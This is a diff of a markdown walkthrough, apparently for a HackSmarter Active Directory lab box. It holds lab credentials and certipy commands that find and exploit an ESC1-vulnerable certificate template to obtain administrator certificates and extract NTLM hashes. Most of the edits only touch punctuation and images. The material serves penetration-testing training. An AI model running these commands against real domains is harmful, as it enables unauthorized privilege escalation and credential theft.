@@ -2,7 +2,7 @@
 
 <img width="1333" height="590" alt="image" src="https://github.com/user-attachments/assets/4630bcd0-a678-4713-850a-613a9afcd93e" />
 
-
+<br>
 ```
 faraday:hacksmarter123
 ```
@@ -124,7 +124,7 @@ certipy find -u Soulkiller.svc -p 'MYpassword123#' -dc-ip 10.0.23.89 -stdout -vu
 <br>
 <img width="1226" height="1421" alt="image" src="https://github.com/user-attachments/assets/f29431a4-097b-487a-b8e5-b620f8b510e2" />
 
-we can see the domain is vuln to ESC1 
+we can see the domain is vuln to ESC1. 
 
 <br>
 - Exploiting ESC1
@@ -135,25 +135,26 @@ certipy req -u Soulkiller.svc -p 'MYpassword123#' -ca hacksmarter-DC01-CA -templ
 <br>
 <img width="1441" height="215" alt="image" src="https://github.com/user-attachments/assets/2b5b49e5-855b-48c1-9707-b68e128af2af" />
 
-we got admin pfx certificate 
+we got admin pfx certificate. 
 <br>
 
 <img width="1141" height="223" alt="image" src="https://github.com/user-attachments/assets/81a23225-17f5-4b9d-97ec-5a8a94c00ed9" />
 
-Trying to extract ntlm hash from the pfx file, we got an error password expired 
+Trying to extract ntlm hash from the pfx file, we got an error password expired. 
 <br>
 
 - Trying another way 
 
-![[Pasted image 20261202102616.png]]
-checking back in bloodhound, we can see another administrator `the_emperor`
+<img width="1228" height="632" alt="image" src="https://github.com/user-attachments/assets/c819b1ff-70bb-4ea6-806c-a56e3f837e36" />
 
+checking back in bloodhound, to enumerate other Administrator accounts we can see another administrator `the_emperor`.
+<br>
 ```
 certipy req -u Soulkiller.svc -p 'MYpassword123#' -ca hacksmarter-DC01-CA -template AI_Takeover -upn the_emperor@hacksmarter.local -dc-ip 10.0.23.89
 ```
 request new admin pfx cert file 
-
->extracting new admin hash
+<br>
+- Extracting new admin hash
 
 ```bash
 ┌──(n16hth4wk㉿n16hth4wk-sec)-[~/Documents/HackSmarter/Arasaka]
